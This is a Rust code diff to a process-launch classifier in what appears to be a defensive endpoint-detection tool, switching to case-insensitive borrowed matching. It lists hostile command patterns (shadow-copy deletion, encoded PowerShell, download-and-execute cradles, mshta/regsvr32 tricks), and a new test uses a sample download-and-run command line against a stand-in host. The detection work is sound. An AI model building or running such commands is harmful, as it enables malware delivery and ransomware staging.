@@ -180,9 +180,12 @@ pub fn classify_launch(image: &str, parent_image: Option<&str>, command_line: Op
         e.flags.push(F::DocumentParent);
     }
     let Some(command) = command_line.filter(|s| s.len() <= 32 * 1024) else { return e };
-    let text = command.to_ascii_lowercase();
-    let tokens = argument_tokens(&text);
-    let has = |word: &str| tokens.contains(&word);
+    // Borrow the short-lived scrubbed input instead of making a second copy
+    // of potentially sensitive arguments in an ordinary heap allocation.
+    let tokens = argument_tokens(command);
+    let has = |word: &str| tokens.iter().any(|token| token.eq_ignore_ascii_case(word));
+    let contains =
+        |word: &str| command.as_bytes().windows(word.len()).any(|part| part.eq_ignore_ascii_case(word.as_bytes()));
     let delete = has("delete") || has("/delete");
     let recovery = match name.as_str() {
         "vssadmin.exe" => delete && has("shadows"),
@@ -202,26 +205,31 @@ pub fn classify_launch(image: &str, parent_image: Option<&str>, command_line: Op
         }
         return e;
     }
-    if tokens.iter().any(|t| matches!(*t, "-encodedcommand" | "-enc" | "-ec" | "/encodedcommand")) {
+    if ["-encodedcommand", "-enc", "-ec", "/encodedcommand"].iter().any(|word| has(word)) {
         e.flags.push(F::Encoded);
     }
-    let url = text.contains("http://") || text.contains("https://");
+    let url = contains("http://") || contains("https://");
     let downloader = ["downloadstring", "downloadfile", "invoke-webrequest", "invoke-restmethod", "start-bitstransfer"]
         .iter()
-        .any(|s| text.contains(s))
+        .any(|s| contains(s))
         || (url && (has("iwr") || has("irm") || matches!(name.as_str(), "curl.exe" | "wget.exe" | "bitsadmin.exe")))
         || (name == "certutil.exe" && url && has("-urlcache"));
     let executor = has("iex")
-        || text.contains("invoke-expression")
-        || text.contains("start-process")
-        || (text.contains("&&") && tokens.iter().any(|s| s.ends_with(".exe") || s.ends_with(".ps1")));
+        || contains("invoke-expression")
+        || contains("start-process")
+        || (contains("&&")
+            && tokens.iter().any(|s| {
+                s.as_bytes()
+                    .get(s.len().saturating_sub(4)..)
+                    .is_some_and(|tail| tail.eq_ignore_ascii_case(b".exe") || tail.eq_ignore_ascii_case(b".ps1"))
+            }));
     if downloader {
         e.flags.push(F::DownloadsPayload);
     }
     if executor {
         e.flags.push(F::ExecutesPayload);
     }
-    if (name == "mshta.exe" && url) || (name == "regsvr32.exe" && url && text.contains("scrobj.dll")) {
+    if (name == "mshta.exe" && url) || (name == "regsvr32.exe" && url && contains("scrobj.dll")) {
         e.flags.extend([F::DownloadsPayload, F::ExecutesPayload]);
     }
     e.bound();
@@ -533,5 +541,22 @@ mod tests {
             classify_launch("bcdedit.exe", None, Some("bcdedit /set {default} recoveryenabled No")).kind,
             K::RecoveryChanged
         );
+    }
+
+    #[test]
+    fn borrowed_argument_classification_preserves_case_insensitive_matching() {
+        let lower = classify_launch(
+            "powershell.exe",
+            Some("winword.exe"),
+            Some("powershell -enc secret; iwr https://example.invalid/秘密 && payload.exe"),
+        );
+        let upper = classify_launch(
+            "powershell.exe",
+            Some("WINWORD.EXE"),
+            Some("POWERSHELL -ENC SECRET; IWR HTTPS://EXAMPLE.INVALID/秘密 && PAYLOAD.EXE"),
+        );
+        assert_eq!(lower.flags, upper.flags);
+        assert_eq!(assess_security(&upper, None, false, false).level, RiskLevel::Suspicious);
+        assert!(!serde_json::to_string(&upper).unwrap().contains("SECRET"));
     }
 }
